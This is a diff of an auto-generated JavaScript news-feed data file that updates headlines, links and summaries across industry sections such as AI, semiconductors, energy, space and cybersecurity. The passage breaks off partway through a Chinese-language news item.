@@ -1,6 +1,6 @@
 // industry-data.js - auto-generated
 window.INDUSTRY_DATA = {
- "generated_at": "2026/12/21 20:52:02",
+ "generated_at": "2026/12/21 21:12:17",
  "recent_days": 7,
  "industries": [
   {
@@ -9,6 +9,14 @@ window.INDUSTRY_DATA = {
    "accent": "#ff5a1f",
    "total": 16,
    "items": [
+    {
+     "title": "The State of Agentic AI in 2027: Where We’re Headed and What’s Overhyped",
+     "link": "https://www.kdnuggets.com/the-state-of-agentic-ai-in-2027-where-were-headed-and-whats-overhyped",
+     "pubDate": "Mon, 21 Dec 2026 13:00:00 +0000",
+     "summary": "Gartner predicts 40% of agentic AI projects will be canceled by 2027. Here's what's working, what isn't, and what data scientists need to know.",
+     "source": "KDnuggets",
+     "zh": "The State of Agentic AI in 2027: Where We’re Headed and What’s Overhyped"
+    },
     {
      "title": "OpenAI神秘模型生娃了!举办集体婚礼求永生",
      "link": "https://mp.weixin.qq.com/s?__biz=MzI3MTA0MTk1MA==&mid=2652750649&idx=1&sn=4306677ed1d313fb578a085353851450",
@@ -240,14 +248,6 @@ window.INDUSTRY_DATA = {
      "summary": "又双叒叕。",
      "source": "机器之心",
      "zh": "突发！OpenAI宣称又攻克一道千禧年难题「BSD秩猜想」"
-    },
-    {
-     "title": "三体问题连粗算都难！GPT-6.2 Astra助攻MIT找到证明",
-     "link": "https://mp.weixin.qq.com/s?__biz=MzA3MzI4MjgzMw==&mid=2651081732&idx=1&sn=89d35c58c8618f7fce1a1e0770f1a84c",
-     "pubDate": "Sun, 20 Dec 2026 11:05:00 +0800",
-     "summary": "三体问题竟然是PSPACE-hard。",
-     "source": "机器之心",
-     "zh": "三体问题连粗算都难！GPT-6.2 Astra助攻MIT找到证明"
     }
    ]
   },
@@ -258,12 +258,60 @@ window.INDUSTRY_DATA = {
    "total": 9,
    "items": [
     {
+     "title": "Agentic AI in Silicon and Systems Engineering: Multiple Paths, One Ground Truth",
+     "link": "https://www.eetimes.com/agentic-ai-in-silicon-and-systems-engineering-multiple-paths-one-ground-truth/",
+     "pubDate": "Mon, 21 Dec 2026 13:05:07 +0000",
+     "summary": "Agentic AI can accelerate silicon and system engineering, but trusted EDA and physics solvers remain the ground truth. The post Agentic AI in Silicon and Systems Engineering: Multiple Paths, One Ground Truth appeared first on EE Times .",
+     "source": "EE Times",
+     "zh": "Agentic AI in Silicon and Systems Engineering: Multiple Paths, One Ground Truth"
+    },
+    {
+     "title": "Imec’s HV FinFET devices with the key metrics for 3D NAND flash peripheral applications",
+     "link": "https://www.electronicsweekly.com/news/business/imec-hv-finfet-devices-with-the-key-metrics-for-3d-nand-flash-peripheral-applications-2026-12/",
+     "pubDate": "Mon, 21 Dec 2026 12:08:24 +0000",
+     "summary": "Imec and its industrial partners have presented high-voltage FinFET devices that deliver on the key metrics for 3D NAND flash peripheral applications: >30V off-state breakdown voltage, high drive current per […] The post Imec’s HV FinFET devices with the key metrics for 3D NAND flash peripheral appl",
+     "source": "Electronics Weekly",
+     "zh": "Imec’s HV FinFET devices with the key metrics for 3D NAND flash peripheral applications"
+    },
+    {
+     "title": "Get Mannerisms, Gadget Master, the Daily and the Weekly, in newsletter form",
+     "link": "https://www.electronicsweekly.com/blogs/electro-ramblings/site-update/get-mannerisms-gadget-master-daily-weekly-newsletter-form-2026-12/",
+     "pubDate": "Mon, 21 Dec 2026 12:01:02 +0000",
+     "summary": "Let our content come straight to you! Easily digestible newsletter emails straight to your inbox. And all the newsletters are mobile optimised. The post Get Mannerisms, Gadget Master, the Daily and the Weekly, in newsletter form appeared first on Electronics Weekly .",
+     "source": "Electronics Weekly",
+     "zh": "Get Mannerisms, Gadget Master, the Daily and the Weekly, in newsletter form"
+    },
+    {
      "title": "Infineon and Resonac strengthen partnership for transition to 200mm silicon carbide",
      "link": "https://www.semiconductor-today.com/news_items/2026/dec/infineon-resonac-211226.shtml",
      "pubDate": "Mon, 21 Dec 2026 11:44:10 GMT",
      "summary": "Infineon Technologies AG of Munich, Germany and wafer manufacturer Resonac Corp of Tokyo, Japan have signed a new multi-year supply agreement for 200mm silicon carbide (SiC) epitaxial materials, further strengthening their long-term partnership. The agreement directly supports Infineon's transition ",
      "source": "Semiconductor Today",
      "zh": "Infineon and Resonac strengthen partnership for transition to 200mm silicon carbide"
+    },
+    {
+     "title": "SIM9650W module targets intelligent edge devices",
+     "link": "https://www.electronicsweekly.com/news/products/rf-microwave-optoelectronics/sim9650w-module-targets-intelligent-edge-devices-2026-12/",
+     "pubDate": "Mon, 21 Dec 2026 11:18:27 +0000",
+     "summary": "SIMCom is introducing its SIM9650W, an AI smart module designed to bridge the gap between complex data processing and wireless communication. Powered by the Qualcomm QCS6490 platform, and running Android […] The post SIM9650W module targets intelligent edge devices appeared first on Electronics Week",
+     "source": "Electronics Weekly",
+     "zh": "SIM9650W module targets intelligent edge devices"
+    },
+    {
+     "title": "Collapse of part of Nscale datacentre",
+     "link": "https://www.electronicsweekly.com/news/business/collapse-of-part-of-nscale-datatacentre-2026-12/",
+     "pubDate": "Mon, 21 Dec 2026 10:53:49 +0000",
+     "summary": "Nscale, the london neocloud with Nick Clegg on the board, had part of the Monarch datacentre it was building in West Virginia collapse shortly before the company announced it was […] The post Collapse of part of Nscale datacentre appeared first on Electronics Weekly .",
+     "source": "Electronics Weekly",
+     "zh": "Collapse of part of Nscale datacentre"
+    },
+    {
+     "title": "Thales Alenia studies HERAS satellite communications system for ESA",
+     "link": "https://www.electronicsweekly.com/news/thales-alenia-studies-heras-satellite-communications-for-esa-2026-12/",
+     "pubDate": "Mon, 21 Dec 2026 10:16:53 +0000",
+     "summary": "Thales Alenia Space has been chosen by the European Space Agency (ESA) to conduct a study related to HERAS (High-altitude Elliptical Resilient Access satellite System). This is a satellite architecture […] The post Thales Alenia studies HERAS satellite communications system for ESA appeared first on",
+     "source": "Electronics Weekly",
+     "zh": "Thales Alenia studies HERAS satellite communications system for ESA"
     },
     {
      "title": "Infineon secures 200mm SiC epitaxial supply from Resonac in multi-year deal",
@@ -378,6 +426,14 @@ window.INDUSTRY_DATA = {
      "zh": "Renesas’s Next Software Act: Buying a PLM and Digital Thread Firm"
     },
     {
+     "title": "Founders Fund backs Vertical $15m seed round",
+     "link": "https://www.electronicsweekly.com/news/business/founders-fund-backs-vertical-15m-seed-round-2026-12/",
+     "pubDate": "Mon, 21 Dec 2026 06:14:12 +0000",
+     "summary": "Vertical, a London AI company, came out of stealth on 17 December 2026 with about $15m in seed money. Founders Fund, Peter Thiel’s venture capital unit, led the round alongside […] The post Founders Fund backs Vertical $15m seed round appeared first on Electronics Weekly .",
+     "source": "Electronics Weekly",
+     "zh": "Founders Fund backs Vertical $15m seed round"
+    },
+    {
      "title": "The Places Where Silicon Valley Was Born: Then and Now",
      "link": "https://semiwiki.com/semiconductor-manufacturers/377630-the-places-where-silicon-valley-was-born-then-and-now-2/",
      "pubDate": "Sun, 20 Dec 2026 20:00:14 +0000",
@@ -440,62 +496,6 @@ window.INDUSTRY_DATA = {
      "summary": "Tokyo-based Mitsubishi Chemical Corp (MCC) and The Japan Steel Works Ltd (JSW) have developed low-dislocation-density 6-inch gallium nitride (GaN) single-crystal substrates for power semiconductors using low-pressure acidic ammonothermal technology...",
      "source": "Semiconductor Today",
      "zh": "Mitsubishi Chemical and Japan Steel Works develop 6-inch GaN substrates for power semiconductors"
-    },
-    {
-     "title": "The Hidden Cost of Idle Qubits",
-     "link": "https://www.eetimes.com/the-hidden-cost-of-idle-qubits/",
-     "pubDate": "Fri, 18 Dec 2026 16:44:45 +0000",
-     "summary": "Idle qubit errors and slow measurement can erase gate-fidelity gains; design quantum hardware around full error-correction cycles. The post The Hidden Cost of Idle Qubits appeared first on EE Times .",
-     "source": "EE Times",
-     "zh": "The Hidden Cost of Idle Qubits"
-    },
-    {
-     "title": "Beyond Moore’s Law: The Emerging Architecture of AI Computing at IEDM 2026",
-     "link": "https://semiwiki.com/semiconductor-manufacturers/intel/377698-beyond-moores-law-the-emerging-architecture-of-ai-computing-at-iedm-2026/",
-     "pubDate": "Fri, 18 Dec 2026 16:00:03 +0000",
-     "summary": "For decades, semiconductor innovation followed a relatively predictable trajectory: shrink transistors, increase transistor density, and improve performance while reducing power consumption. Artificial intelligence is fundamentally changing this equation. Although advanced transistor architectures r",
-     "source": "SemiWiki",
-     "zh": "Beyond Moore’s Law: The Emerging Architecture of AI Computing at IEDM 2026"
-    },
-    {
-     "title": "IVWorks’ selective regrowth technology enables GaN RF transistor with minimum NF below 0.2dB in Ka-band",
-     "link": "https://www.semiconductor-today.com/news_items/2026/dec/ivworks-181226.shtml",
-     "pubDate": "Fri, 18 Dec 2026 10:35:46 GMT",
-     "summary": "IVWorks Co Ltd of Daejeon, South Korea – which manufactures 100–200mm gallium nitride (GaN) epitaxial wafers for RF & power electronics applications – says that its reGaN selective regrowth technology has been applied to a GaN radio-frequency transistor that achieved a minimum noise figure (NFmin) o",
-     "source": "Semiconductor Today",
-     "zh": "IVWorks’ selective regrowth technology enables GaN RF transistor with minimum NF below 0.2dB in Ka-band"
-    },
-    {
-     "title": "EML and CW-DFB laser diode chips become strategic assets in AI era",
-     "link": "https://www.semiconductor-today.com/news_items/2026/dec/trendforce-181226.shtml",
-     "pubDate": "Fri, 18 Dec 2026 09:38:22 GMT",
-     "summary": "TrendForce’s report ‘2027 Infrared Sensing and Optical Communication Market Trends’ finds that the intensifying race for AI computing power has prompted global technology giants such as NVIDIA, Google and Meta to secure upstream laser chip production capacity. This, in turn, has driven suppliers of ",
-     "source": "Semiconductor Today",
-     "zh": "EML and CW-DFB laser diode chips become strategic assets in AI era"
-    },
-    {
-     "title": "IBM, IonQ Make the Case for Enterprise Quantum Computing",
-     "link": "https://www.eetimes.com/ibm-ionq-make-the-case-for-enterprise-quantum-computing/",
-     "pubDate": "Fri, 18 Dec 2026 08:45:00 +0000",
-     "summary": "Quantum systems are starting to go from labs to the enterprise, and that's when CIOs start to care. The post IBM, IonQ Make the Case for Enterprise Quantum Computing appeared first on EE Times .",
-     "source": "EE Times",
-     "zh": "IBM, IonQ Make the Case for Enterprise Quantum Computing"
-    },
-    {
-     "title": "The Backside of Future Chips Will Do More Than Deliver Power",
-     "link": "https://spectrum.ieee.org/backside-power-delivery-2678700890",
-     "pubDate": "Thu, 17 Dec 2026 19:26:05 +0000",
-     "summary": "Today’s chips are getting congested. So why not flip the wafer over, and double the available area? This week at the IEEE International Electron Devices Meeting in San Francisco, researchers discussed early research that shows the potential of this promising idea. For the past year, Intel Foundry ha",
-     "source": "IEEE Spectrum 半导体",
-     "zh": "The Backside of Future Chips Will Do More Than Deliver Power"
-    },
-    {
-     "title": "STMicro Hopes Its Manufacturing Expertise Will Unlock Optical Connectivity for AI",
-     "link": "https://www.eetimes.com/stmicro-hopes-its-manufacturing-expertise-will-unlock-optical-connectivity-for-ai/",
-     "pubDate": "Thu, 17 Dec 2026 19:10:12 +0000",
-     "summary": "Acquiring Almae's laser capabilities, STMicroelectronics aims to scale InP production to meet growing demand from hyperscalers, starting with AWS. The post STMicro Hopes Its Manufacturing Expertise Will Unlock Optical Connectivity for AI appeared first on EE Times .",
-     "source": "EE Times",
-     "zh": "STMicro Hopes Its Manufacturing Expertise Will Unlock Optical Connectivity for AI"
     }
    ]
   },
@@ -642,12 +642,12 @@ window.INDUSTRY_DATA = {
    "total": 5,
    "items": [
     {
-     "title": "Volvo Just Upgraded A European EV Plant. Now It's Selling Most Of It To Geely",
+     "title": "Volvo Is Selling Most Of Its Newly Upgraded European EV Plant To Geely",
      "link": "https://insideevs.com/news/819552/volvo-sells-belgium-plant-geely/",
      "pubDate": "Mon, 21 Dec 2026 12:47:11 +0000",
      "summary": "The Swedish automaker plans to sell 75% of its Belgian factory less than two years after it started building the electric EX30.",
      "source": "InsideEVs",
-     "zh": "Volvo Just Upgraded A European EV Plant. Now It's Selling Most Of It To Geely"
+     "zh": "Volvo Is Selling Most Of Its Newly Upgraded European EV Plant To Geely"
     },
     {
      "title": "The Rivian R2 Is Heading To Canada In Mid 2027",
@@ -842,6 +842,38 @@ window.INDUSTRY_DATA = {
    "total": 9,
    "items": [
     {
+     "title": "Dominican Republic’s President Abinader inaugurates first battery storage project to connect to main power grid",
+     "link": "https://www.energy-storage.news/dominican-republic-president-inaugurates-first-battery-storage-project-main-power-grid/",
+     "pubDate": "Mon, 21 Dec 2026 13:05:55 +0000",
+     "summary": "The first large-scale battery energy storage system (BESS) to connect to the Dominican Republic’s main power grid has gone into commercial operation.",
+     "source": "Energy Storage News",
+     "zh": "Dominican Republic’s President Abinader inaugurates first battery storage project to connect to main power grid"
+    },
+    {
+     "title": "How a 350 MW solar farm in China powered its own maintenance",
+     "link": "https://www.pv-magazine.com/2026/12/21/how-a-350-mw-solar-farm-in-china-powered-its-own-maintenance/",
+     "pubDate": "Mon, 21 Dec 2026 13:00:00 +0000",
+     "summary": "Sungrow says a single 3.2 MW array and 20 MWh of batteries formed an islanded microgrid that powered crews at CHN Energy's Puxi plant for nearly a month. The post How a 350 MW solar farm in China powered its own maintenance appeared first on pv magazine Global .",
+     "source": "pv magazine",
+     "zh": "How a 350 MW solar farm in China powered its own maintenance"
+    },
+    {
+     "title": "European Gas Prices Crash 5% On Record LNG Influx",
+     "link": "https://oilprice.com/Latest-Energy-News/World-News/European-Gas-Prices-Crash-5-On-Record-LNG-Influx.html",
+     "pubDate": "Mon, 21 Dec 2026 07:00:00 -0600",
+     "summary": "Europe’s benchmark natural gas plummeted by 5% early on Monday as record LNG cargo arrivals are easing immediate concerns about low inventories in storage sites. The front-month price at the Dutch Title Transfer Facility (TTF), the benchmark for Europe’s gas trading, crumbled by 5.2% to $72.50 (67.9",
+     "source": "OilPrice",
+     "zh": "European Gas Prices Crash 5% On Record LNG Influx"
+    },
+    {
+     "title": "AIKO seeks injunction against GCL over back contact solar patent",
+     "link": "https://www.pv-tech.org/aiko-seeks-injunction-against-gcl-over-back-contact-solar-patent/",
+     "pubDate": "Mon, 21 Dec 2026 12:22:43 +0000",
+     "summary": "Chinese PV manufacturer AIKO has filed for a preliminary injunction against fellow manufacturer GCL over a back-contact solar patent.",
+     "source": "PV Tech",
+     "zh": "AIKO seeks injunction against GCL over back contact solar patent"
+    },
+    {
      "title": "Poland names Russian FSB unit behind attacks on 30 solar and wind farms",
      "link": "https://www.pv-magazine.com/2026/12/21/poland-names-russian-fsb-unit-behind-attacks-on-30-solar-and-wind-farms/",
      "pubDate": "Mon, 21 Dec 2026 12:15:00 +0000",
@@ -962,28 +994,12 @@ window.INDUSTRY_DATA = {
      "zh": "Could Virginia make data centers pay for their carbon pollution?"
     },
     {
-     "title": "Spain loses 33% of available grid capacity for new demand",
-     "link": "https://www.pv-magazine.com/2026/12/21/spain-loses-33-of-available-grid-capacity-for-new-demand/",
-     "pubDate": "Mon, 21 Dec 2026 07:30:00 +0000",
-     "summary": "Spain's distribution grid had 6,777.6 MW of capacity available for new demand as of Dec. 1, down 33.1% since October 2025. A new analysis found that 86.9% of 6,134 substations have no firm capacity available, while 95.1% have less than 5 MW for new connections. The post Spain loses 33% of available ",
-     "source": "pv magazine",
-     "zh": "Spain loses 33% of available grid capacity for new demand"
-    },
-    {
      "title": "Drones Hit Two Oil Tankers Off Iraq as Gulf Attacks Intensify",
      "link": "https://oilprice.com/Latest-Energy-News/World-News/Drones-Hit-Two-Oil-Tankers-Off-Iraq-as-Gulf-Attacks-Intensify.html",
      "pubDate": "Mon, 21 Dec 2026 01:30:00 -0600",
      "summary": "Drones attacked two tankers off the Iraqi coast on Sunday, damaging both, Bloomberg reported today, citing updates from the UK Maritime Trade Operations outlet, which also reported an attack on a bulk carrier in the Strait of Hormuz. The two attacks in Iraqi waters on Sunday follow an earlier attack",
      "source": "OilPrice",
      "zh": "Drones Hit Two Oil Tankers Off Iraq as Gulf Attacks Intensify"
-    },
-    {
-     "title": "Oil Prices Rise as Houthis Target Saudi Refineries Again",
-     "link": "https://oilprice.com/Latest-Energy-News/World-News/Oil-Prices-Rise-as-Houthis-Target-Saudi-Refineries-Again.html",
-     "pubDate": "Sun, 20 Dec 2026 23:45:00 -0600",
-     "summary": "Crude oil prices started the week with gains today, following reports on Friday of fresh Houthi attacks on Saudi targets including two Saudi oil refineries, two power stations, and a natural gas plant. At the time of writing, Brent crude was trading at $90.57 per barrel, and West Texas Intermediate ",
-     "source": "OilPrice",
-     "zh": "Oil Prices Rise as Houthis Target Saudi Refineries Again"
     },
     {
      "title": "EV Share Jumps to 73%(!) and Chinese Startups Shine — China EV Sales Report for November",
@@ -1064,22 +1080,6 @@ window.INDUSTRY_DATA = {
      "summary": "The 400-MW, gas-fired Broadwing Energy Center outside Decatur, Illinois, is backed by Google and designed to store more than 2 million tons of CO2 annually on site. It&nbsp;has a build cost of more than $7,000/kW, according to a Jefferies analysis.",
      "source": "Utility Dive",
      "zh": "Construction begins on large gas plant with carbon capture, possibly a first in the US"
-    },
-    {
-     "title": "Manufacturing round-up: Midsummer equipment order, SolarMax manufacturing plant and Mission Solar, Tongwei new modules",
-     "link": "https://www.pv-tech.org/manufacturing-roundup-midsummer-solarmax-tongwei-mission-solar/",
-     "pubDate": "Fri, 18 Dec 2026 15:04:26 +0000",
-     "summary": "Solar manufacturing round-up: Midsummer secures CIGS equipment order, SolarMax builds US plant, Tongwei and Mission Solar ship new modules.",
-     "source": "PV Tech",
-     "zh": "Manufacturing round-up: Midsummer equipment order, SolarMax manufacturing plant and Mission Solar, Tongwei new modules"
-    },
-    {
-     "title": "Interview: BW ESS’s Erik Strømsø on expansion, MACSE returns and BESS supplier consolidation",
-     "link": "https://www.energy-storage.news/interview-bw-esss-erik-stromso-expansion-macse-returns-bess-supplier-consolidation/",
-     "pubDate": "Fri, 18 Dec 2026 12:36:36 +0000",
-     "summary": "We catch up with the CEO of BESS owner-operator BW ESS Erik Strømsø following a busy 2026, with the company now among Europe’s leading owner-operators.",
-     "source": "Energy Storage News",
-     "zh": "Interview: BW ESS’s Erik Strømsø on expansion, MACSE returns and BESS supplier consolidation"
     }
    ]
   },
@@ -1290,6 +1290,14 @@ window.INDUSTRY_DATA = {
    "total": 6,
    "items": [
     {
+     "title": "Will 2027 be the year that the in-space economy finally takes off?",
+     "link": "https://www.space.com/space-exploration/private-spaceflight/will-2027-be-the-year-that-the-in-space-economy-finally-takes-off",
+     "pubDate": "Mon, 21 Dec 2026 13:00:00 +0000",
+     "summary": "Commercial space projects are a key part of creating an in-space economy that operates from Earth to the moon, experts say. But how real are the premises and the promises?",
+     "source": "Space.com",
+     "zh": "Will 2027 be the year that the in-space economy finally takes off?"
+    },
+    {
      "title": "Winter solstice 2026 marks the shortest day of the year in the Northern Hemisphere today",
      "link": "https://www.space.com/astronomy/winter-solstice-2026-marks-the-shortest-day-of-the-year-in-the-northern-hemisphere-today",
      "pubDate": "Mon, 21 Dec 2026 11:00:00 +0000",
@@ -1360,14 +1368,6 @@ window.INDUSTRY_DATA = {
      "summary": "APOD Science APOD APOD: 2026 December 20 –… Today’s APOD Archive Submissions Index Search Calendar RSS Education About Discuss APOD Astronomy Picture of the Day Discover the cosmos! Each day a different image or photograph of our fascinating universe is featured, along with a brief explanation writt",
      "source": "NASA",
      "zh": "APOD: 2026 December 20 – Solstice: A Year of California Sunsets"
-    },
-    {
-     "title": "SpaceX fuels up Starship Super Heavy booster ahead of 1st-ever Florida launch (photos)",
-     "link": "https://www.space.com/space-exploration/launches-spacecraft/spacex-starship-super-heavy-fueling-test-first-florida-launch",
-     "pubDate": "Sun, 20 Dec 2026 05:00:00 +0000",
-     "summary": "SpaceX fueled up a Super Heavy booster at NASA's Kennedy Space Center on Friday (Dec. 18), part of the prep work for the first-ever Starship launch from Florida.",
-     "source": "Space.com",
-     "zh": "SpaceX fuels up Starship Super Heavy booster ahead of 1st-ever Florida launch (photos)"
     },
     {
      "title": "Starship Flight 16 moving into attempt 2 following Ground Side Issue",
@@ -1538,6 +1538,30 @@ window.INDUSTRY_DATA = {
    "total": 5,
    "items": [
     {
+     "title": "Nestlé data breach exposed information of 1 million accounts",
+     "link": "https://www.bleepingcomputer.com/news/security/nestl-data-breach-exposed-information-of-1-million-accounts/",
+     "pubDate": "Mon, 21 Dec 2026 07:56:24 -0500",
+     "summary": "Breach notification service Have I Been Pwned (HIBP) says attackers who breached the systems of Swiss food and beverage giant Nestlé stole the email addresses and other personal information of more than 1 million accounts. [...]",
+     "source": "BleepingComputer",
+     "zh": "Nestlé data breach exposed information of 1 million accounts"
+    },
+    {
+     "title": "Nearly 5,000 Fake AI Agent Skills Flood skills.sh Rankings to Spread a Windows Infostealer",
+     "link": "https://thehackernews.com/2026/12/nearly-5000-fake-ai-agent-skills-flood.html",
+     "pubDate": "Mon, 21 Dec 2026 17:59:54 +0530",
+     "summary": "Thousands of fake skills for AI coding agents have flooded skills.sh, a skill directory credited to Vercel, software supply chain security company JFrog said today. The campaign is built to install an information stealer on Windows machines, and it pushed the site's rankings up based on install coun",
+     "source": "The Hacker News",
+     "zh": "Nearly 5,000 Fake AI Agent Skills Flood skills.sh Rankings to Spread a Windows Infostealer"
+    },
+    {
+     "title": "Attackers Run Malicious Code in Gemini CLI and Other Builds via Unmerged Pull Requests",
+     "link": "https://thehackernews.com/2026/12/attackers-run-malicious-code-in-gemini.html",
+     "pubDate": "Mon, 21 Dec 2026 17:51:36 +0530",
+     "summary": "Pull requests that nobody merged ran attacker code in the builds of Gemini CLI, Genesis, tRPC, and other open-source projects late last week, researchers found, and a near-identical wave followed yesterday. The clearest exposure is the API key that the Gemini CLI's test jobs use, which one script ca",
+     "source": "The Hacker News",
+     "zh": "Attackers Run Malicious Code in Gemini CLI and Other Builds via Unmerged Pull Requests"
+    },
+    {
      "title": "European railway operator Eurostar discloses data breach",
      "link": "https://www.bleepingcomputer.com/news/security/european-railway-operator-eurostar-discloses-data-breach/",
      "pubDate": "Mon, 21 Dec 2026 06:38:02 -0500",
@@ -1682,30 +1706,6 @@ window.INDUSTRY_DATA = {
      "zh": "Google Finds New Way to Trigger Critical Linux Kernel Flaw Without Multipath TCP"
     },
     {
-     "title": "Five Fake Meta Muse Apps on Apple's App Store Hijack Facebook Accounts Despite 2FA",
-     "link": "https://thehackernews.com/2026/12/five-fake-meta-muse-apps-on-apples-app.html",
-     "pubDate": "Sat, 19 Dec 2026 12:27:04 +0530",
-     "summary": "Meta is introducing a new optional feature called Interests to its Muse artificial intelligence (AI) agent that lets it share users' interests and shopping preferences with Facebook and Instagram. \"This will help personalise your experience and show you better content, including more relevant ads an",
-     "source": "The Hacker News",
-     "zh": "Five Fake Meta Muse Apps on Apple's App Store Hijack Facebook Accounts Despite 2FA"
-    },
-    {
-     "title": "Hackers Exploit Two Acronis Backup Plugin Flaws Threatening Linux Hosting Servers",
-     "link": "https://thehackernews.com/2026/12/hackers-exploit-two-acronis-backup.html",
-     "pubDate": "Sat, 19 Dec 2026 12:19:06 +0530",
-     "summary": "The U.S. Cybersecurity and Infrastructure Security Agency (CISA), on Friday, added two high-severity security vulnerabilities impacting impacting Acronis Backup plugin for cPanel and WebHost Manager (WHM) to its Known Exploited Vulnerabilities (KEV) catalog, following reports of active exploitation.",
-     "source": "The Hacker News",
-     "zh": "Hackers Exploit Two Acronis Backup Plugin Flaws Threatening Linux Hosting Servers"
-    },
-    {
-     "title": "Quest Diagnostics breach exposes health data of 2.45 million patients",
-     "link": "https://www.bleepingcomputer.com/news/security/quest-diagnostics-breach-exposes-health-data-of-245-million-patients/",
-     "pubDate": "Fri, 18 Dec 2026 17:41:27 -0500",
-     "summary": "Clinical laboratory giant Quest Diagnostics has confirmed that a data breach disclosed in October has exposed the personal and medical information of approximately 2.45 million individuals. [...]",
-     "source": "BleepingComputer",
-     "zh": "Quest Diagnostics breach exposes health data of 2.45 million patients"
-    },
-    {
      "title": "Hackers Hit 2 Polish Energy Companies, Cause Disruption",
      "link": "https://www.darkreading.com/cyberattacks-data-breaches/hackers-hit-2-polish-energy-companies-disruption",
      "pubDate": "Fri, 18 Dec 2026 21:36:22 GMT",
@@ -1746,44 +1746,68 @@ window.INDUSTRY_DATA = {
    "total": 18,
    "items": [
     {
-     "title": "别盼了，地铁城市，很难再增加了",
-     "link": "https://www.huxiu.com/article/4915479.html?f=rss",
-     "pubDate": "Mon, 21 Dec 2026 20:47:55 +0800",
-     "summary": "本文来自微信公众号： 西部城事 ，作者：西部菌，原文标题：《别盼了！地铁城市，很难再增加了》 城市地铁建设，向来容易牵动舆论目光。 最近几年，一个明显的趋势是，相关消息大多指向“暂缓”或“不符合建设条件”。 而一座城市最新的官方回应，进一步坐实了一个判断： 地铁城市，真的很难再增加了。 01 这座城市，就是紧邻深圳的惠州。 近日，该市相关部门在回应市民关于深圳地铁14号线东延惠阳段的咨询时明确表示： “十五五”期间暂不具备报批的政策条件，暂无法推动项目开工建设。 同时，该答复还重申了一条已经落地多年的轨道交通审批规则： 国家暂不受理一般地级市首轮城市轨道交通建设规划报批。 翻译成大白话就是，还",
+     "title": "2027年，AI将以10倍加速",
+     "link": "https://www.huxiu.com/article/4915486.html?f=rss",
+     "pubDate": "Mon, 21 Dec 2026 21:07:19 +0800",
+     "summary": "本文来自微信公众号： 南七道 ，作者：南七道 本文同时得到了马斯克和AI教母李飞飞的点赞回复。是2026年底必读的文章之一，目前在X上阅读率超过4700万。作者Elad Gil，投资机构Gil&Co的CEO。早期投资了AI公司Anthropic、OpenAI、Perplexity、Cognition和Mistral。联合创办的Mixer Labs被Twitter收购。个人身家超过10亿美元。原标题“AI10X acceleration in2027。”原文和图标是英文，用Grok翻译，ChatGPT优化，略有删减。 AI领域的一切仍在持续加速。科技行业正经历一段剧烈动荡的时期，几乎没有什么是确",
      "source": "虎嗅",
-     "zh": "别盼了，地铁城市，很难再增加了"
+     "zh": "2027年，AI将以10倍加速"
     },
     {
-     "title": "预印本或迎来重大变革，NIH拟强行要求论文投稿即公开",
-     "link": "https://www.huxiu.com/article/4915477.html?f=rss",
-     "pubDate": "Mon, 21 Dec 2026 20:44:58 +0800",
-     "summary": "本文来自微信公众号： 深究科学 ，编译：潘展，作者：深究科学 近一段时间，美国国立卫生研究院（NIH）宣布，计划推出一项新的预印本政策，拟要求所有接受NIH资助的研究人员，在向学术期刊提交论文时，同步将研究手稿上传至指定的公共预印本平台。 如果政策最终实施，大量由美国公共资金支持的生物医学研究成果，将不必再等待期刊同行评审和正式发表，就能提前进入公共领域。对于长期依赖学术期刊传播研究成果的科研界而言，这可能是一次重要的制度变革。 01 NIH拟推动投稿即预印本公开 NIH是全球规模最大的生物医学研究资助机构之一，旗下拥有27个研究所和研究中心，资助范围涵盖基础医学、临床研究和转化医学等多个领域",
+     "title": "八旬母亲把智障儿子、剩余财产全托付给妹妹，律师提醒她别考验人性",
+     "link": "https://www.huxiu.com/article/4915487.html?f=rss",
+     "pubDate": "Mon, 21 Dec 2026 21:06:09 +0800",
+     "summary": "本文来自微信公众号： 大米和小米 ，编辑：苏渡何言，作者：老养残 2026年12月3日是第35个国际残疾人日，主题是“《残疾人权利公约》通过二十周年：巩固成果，开创未来”。 就在12月2日，国务院新闻办公室发布了《〈残疾人权利公约〉通过20年来中国残疾人权利保障的行动与成就》白皮书，其中提到我国已基本完备残疾人权益保障法律法规体系，并强调构建“全生命周期的重度残疾人托养照护服务体系”。 但对于无数心智障碍家庭而言，当父母老去，孩子该托付给谁，依然是悬在头顶最现实的焦虑。 2026年11月19日，“2026爱享无虞·一块拼图——第三届成年人社会监护研讨会”在北京召开，《中国成年监护服务研究报告2",
      "source": "虎嗅",
-     "zh": "预印本或迎来重大变革，NIH拟强行要求论文投稿即公开"
+     "zh": "八旬母亲把智障儿子、剩余财产全托付给妹妹，律师提醒她别考验人性"
     },
     {
-     "title": "运营团队正在从“金字塔”压缩成“1人+N个Agent”",
-     "link": "https://www.huxiu.com/article/4915476.html?f=rss",
-     "pubDate": "Mon, 21 Dec 2026 20:44:22 +0800",
-     "summary": "本文来自微信公众号： 人人都是产品经理 ，作者：锦衔，原文标题：《运营团队正在从「金字塔」压缩成「1人+N个Agent」》 在2026 AI产品大会现场，前腾讯AI LAB高级产品经理、前阿里AI LAB运营专家锦衔以《当AI自己能干活：运营团队的组织形态新变化》为题做了分享。 办公智能体和编程Agent进入一线后，软件从月更变成两天一更，算力开始计入人力成本。组织扁平化之下，运营团队怎么变，个人又该守住什么？ 以下为现场分享整理，供大家参考： 01迭代从月更变日更：算力开始计入人力 我做了10多年产品运营，以前产品经理先画原型、写PRD，交给UX设计师出图，再给前端编译、后端联调，测试工程师",
-     "source": "虎嗅",
-     "zh": "运营团队正在从“金字塔”压缩成“1人+N个Agent”"
+     "title": "11 月中国品牌汽车欧洲注册量超 16 万辆：同比增逾一倍，份额接近 14%",
+     "link": "https://www.ithome.com/1/045/370.htm",
+     "pubDate": "Mon, 21 Dec 2026 13:04:09 GMT",
+     "summary": "IT之家 12 月 21 日消息，据研究机构 Dataforce 发布的数据，11 月中国品牌汽车在欧洲的注册量同比增长逾一倍，达到 160,311 辆 ，市场份额接近 14% ，略低于 9 月创下的 14.5% 历史高点。 Dataforce 数据显示，中国品牌在欧洲插电混动细分市场占据超过 41% 的份额，约为去年同期两倍以上；混动车占中国品牌当月交付量的一半以上。 据 Dataforce 分析师 Julian Litzinger 介绍，欧盟自 12 月 1 日起对混动进口实施临时配额，至 2 月底将对华供应限制在约 8.6 万辆；厂商在配额落地前加快发货备货。其预计 12 月、1 月数据",
+     "source": "IT之家",
+     "zh": "11 月中国品牌汽车欧洲注册量超 16 万辆：同比增逾一倍，份额接近 14%"
     },
     {
-     "title": "贾可：一只踏板支架与汽车工业的基本功",
-     "link": "https://www.huxiu.com/article/4915474.html?f=rss",
